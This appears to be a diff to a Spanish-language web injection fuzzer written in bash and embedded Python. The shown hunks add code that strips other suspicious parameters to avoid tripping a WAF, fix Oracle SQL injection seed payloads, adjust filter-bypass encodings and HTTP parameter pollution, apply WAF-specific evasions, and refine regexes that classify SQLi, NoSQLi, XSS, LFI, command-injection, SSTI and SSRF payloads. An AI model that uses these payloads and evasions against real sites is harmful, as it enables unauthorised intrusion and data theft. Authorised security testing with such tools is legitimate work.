@@ -238,7 +238,7 @@ rebuild_url() {
   # $5 optionally names the existing param to replace (for param-name variants);
   # defaults to $2. The emitted key is always $2.
   python3 - "$1" "$2" "$3" "$4" "${5:-$2}" <<'PY'
-import sys, urllib.parse
+import sys, urllib.parse, re
 url = sys.argv[1]
 target_param = sys.argv[2]
 new_value = sys.argv[3]
@@ -248,6 +248,12 @@ p = urllib.parse.urlsplit(url)
 pairs = urllib.parse.parse_qsl(p.query, keep_blank_values=True)
 out = []
 found = False
+
+def is_suspicious(v):
+    if not v:
+        return False
+    vl = v.lower()
+    return bool(re.search(r"('|\"|<|>|--|/\*|union|select|\bor\b|\band\b|sleep\(|benchmark\(|\{|\}|\$|%27|%3c|%3e|\.\./)", vl))
 
 def encode_raw(val):
     # preserve existing %xx sequences and common bypass chars, but make transport-safe
@@ -271,7 +277,11 @@ for k, v in pairs:
             out.append(urllib.parse.quote(target_param, safe='') + '=' + encode_raw(new_value))
         found = True
     else:
-        out.append(urllib.parse.quote(k, safe='') + '=' + urllib.parse.quote(v, safe=''))
+        vv = v
+        # When fuzzing one param, neutralize other suspicious params so they don't trigger the WAF
+        if is_suspicious(v):
+            vv = 'test'
+        out.append(urllib.parse.quote(k, safe='') + '=' + urllib.parse.quote(vv, safe=''))
 if not found:
     if mode == 'encode':
         out.append(urllib.parse.quote(target_param, safe='') + '=' + urllib.parse.quote(new_value, safe=''))
@@ -295,17 +305,22 @@ build_url_hpp() {
   # Replaces first occurrence of match_name with emit_name=payload and
   # appends a duplicate emit_name=payload (HTTP Parameter Pollution).
   python3 - "$1" "$2" "$3" "$4" <<'PY'
-import sys, urllib.parse
+import sys, urllib.parse, re
 url, match_param, emit_param, new_value = sys.argv[1], sys.argv[2], sys.argv[3], sys.argv[4]
 p = urllib.parse.urlsplit(url)
 pairs = urllib.parse.parse_qsl(p.query, keep_blank_values=True)
 out=[]; found=False
+def is_suspicious(v):
+    if not v: return False
+    vl=v.lower()
+    return bool(re.search(r"('|\"|<|>|--|/\*|union|select|\bor\b|\band\b|sleep\(|benchmark\(|\{|\}|[$]|%27|%3c|%3e|\.\./)", vl))
 for k,v in pairs:
     if k.lower()==match_param.lower() and not found:
         out.append(urllib.parse.quote(emit_param,safe='')+'='+urllib.parse.quote(new_value,safe=''))
         found=True
     else:
-        out.append(urllib.parse.quote(k,safe='')+'='+urllib.parse.quote(v,safe=''))
+        vv = 'test' if is_suspicious(v) else v
+        out.append(urllib.parse.quote(k,safe='')+'='+urllib.parse.quote(vv,safe=''))
 if not found:
     out.append(urllib.parse.quote(emit_param,safe='')+'='+urllib.parse.quote(new_value,safe=''))
 out.append(urllib.parse.quote(emit_param,safe='')+'='+urllib.parse.quote(new_value,safe=''))
@@ -670,7 +685,7 @@ EOF
 }
 
 seed_oracle() {
-  cat <<'EOF
+  cat <<'EOF'
 ' UNION SELECT NULL,NULL,NULL FROM dual-- -
 ' UNION SELECT banner FROM v$version-- -
 ' UNION SELECT table_name,column_name FROM all_tab_columns-- -
@@ -1210,7 +1225,7 @@ add(p.replace('"','%22').replace("'",'%27'))
 add(urllib.parse.quote(p, safe=''))
 add(urllib.parse.quote(urllib.parse.quote(p, safe=''), safe=''))
 add(p.replace('true','True').replace('false','False'))
-add(re.sub(r'\$ne','\$ne"',p))
+add(re.sub(r'[$]ne','$ne"',p))
 add(p.replace('{','{ ').replace('}', ' }'))
 add(p.replace('=', '%3d'))
 add(p.replace('&','%26'))
@@ -1661,7 +1676,7 @@ add(re.sub(r'\bor\b', ' OR ', p, flags=re.I))
 add(re.sub(r'\band\b', ' AND ', p, flags=re.I))
 
 # Oracle specific bypasses
-add(re.sub(r'--', NULL, p))
+add(re.sub(r'--', '', p))
 add(re.sub(r'\bor\b', ' OR ', p, flags=re.I))
 add(re.sub(r'\band\b', ' AND ', p, flags=re.I))
 
@@ -2215,15 +2230,15 @@ def param_score(name, value):
     name_lc = name.lower()
     if re.search(r"(union\s+select|select.+from|or\s+1=1|and\s+1=1|--|#|/\*|information_schema|sleep\(|benchmark\(|waitfor)", vl):
         s += 50
-    if re.search(r"(\$ne|\$gt|\$lt|\$where|\{\$ne|\$regex|true,|false,)", vl):
+    if re.search(r"([$]ne|[$]gt|[$]lt|[$]where|\{[$]ne|[$]regex|true,|false,)", vl):
         s += 40
     if re.search(r"(<script|javascript:|onerror=|onload=|alert\(|<svg|<img)", vl):
         s += 35
     if re.search(r"(\.\./|\.\.\\\\|/etc/passwd|php://|file://|expect://)", vl):
         s += 30
-    if re.search(r"(;.*cat|;.*ls|;.*id|;.*whoami|\||\$\(|\|)", vl):
+    if re.search(r"(;.*cat|;.*ls|;.*id|;.*whoami|\||[$]\(|\|)", vl):
         s += 25
-    if re.search(r"(\{\{.*\}\}|\$\{.*\}|<%.*%>|#\{.*\})", value or ''):
+    if re.search(r"(\{\{.*\}\}|[$]\{.*\}|<%.*%>|#\{.*\})", value or ''):
         s += 30
     if re.search(r"(gopher://|dict://|169\.254\.169\.254|127\.0\.0\.1|localhost|metadata\.google)", vl):
         s += 25
@@ -2268,15 +2283,15 @@ if chosen:
         attack_types.append('sqli')
     elif re.search(r"('|\"|%27|%22).*(or|and).*(=|like)", vl):
         attack_types.append('sqli')
-    if re.search(r"(\$ne|\$gt|\$lt|\$where|\{\$ne|\$regex|true,|false,)", vl):
+    if re.search(r"([$]ne|[$]gt|[$]lt|[$]where|\{[$]ne|[$]regex|true,|false,)", vl):
         attack_types.append('nosqli')
     if re.search(r"(<script|javascript:|onerror=|onload=|alert\(|<svg|<img)", vl):
         attack_types.append('xss')
     if re.search(r"(\.\./|\.\.\\\\|/etc/passwd|php://|file://|expect://)", vl):
         attack_types.append('lfi')
-    if re.search(r"(;.*cat|;.*ls|;.*id|;.*whoami|\||\$\(|\|)", vl):
+    if re.search(r"(;.*cat|;.*ls|;.*id|;.*whoami|\||[$]\(|\|)", vl):
         attack_types.append('rce')
-    if re.search(r"(\{\{.*\}\}|\$\{.*\}|<%.*%>|#\{.*\})", v):
+    if re.search(r"(\{\{.*\}\}|[$]\{.*\}|<%.*%>|#\{.*\})", v):
         attack_types.append('ssti')
     if re.search(r"(gopher://|dict://|169\.254\.169\.254|127\.0\.0\.1|localhost|metadata\.google)", vl):
         attack_types.append('ssrf')
@@ -2540,10 +2555,12 @@ if is_blocked "$BASELINE_CODE" "$BODY_FILE" "$BASELINE_SIZE" "$BASELINE_SIZE"; t
   DETECTED_WAF=$(detect_waf "$BODY_FILE" "$BASELINE_CODE")
   [[ -n "$DETECTED_WAF" && "$DETECTED_WAF" != "unknown" ]] && info "WAF detectado: ${BOLD}${DETECTED_WAF}${RESET}"
   # Apply WAF-specific evasions if in auto mode
-  if [[ $AUTO_MODE -eq 1 && -n "$DETECTED_WAF" && "$DETECTED_WAF" != "unknown" ]]; then
-    local waf_evasions=$(get_waf_specific_evasions "$DETECTED_WAF")
-    info "Evasiones específicas para $DETECTED_WAF: $waf_evasions"
-    EVASION="$waf_evasions"
+  if [[ ${AUTO_MODE:-0} -eq 1 && -n "$DETECTED_WAF" && "$DETECTED_WAF" != "unknown" ]]; then
+    waf_evasions=$(get_waf_specific_evasions "$DETECTED_WAF")
+    if [[ -n "${waf_evasions:-}" ]]; then
+      info "Evasiones específicas para $DETECTED_WAF: $waf_evasions"
+      EVASION="$waf_evasions"
+    fi
   fi
 else
   warn "Baseline NO parece bloqueado (HTTP ${BASELINE_CODE}, size ${BASELINE_SIZE}B, ${BASELINE_TIME}s)."
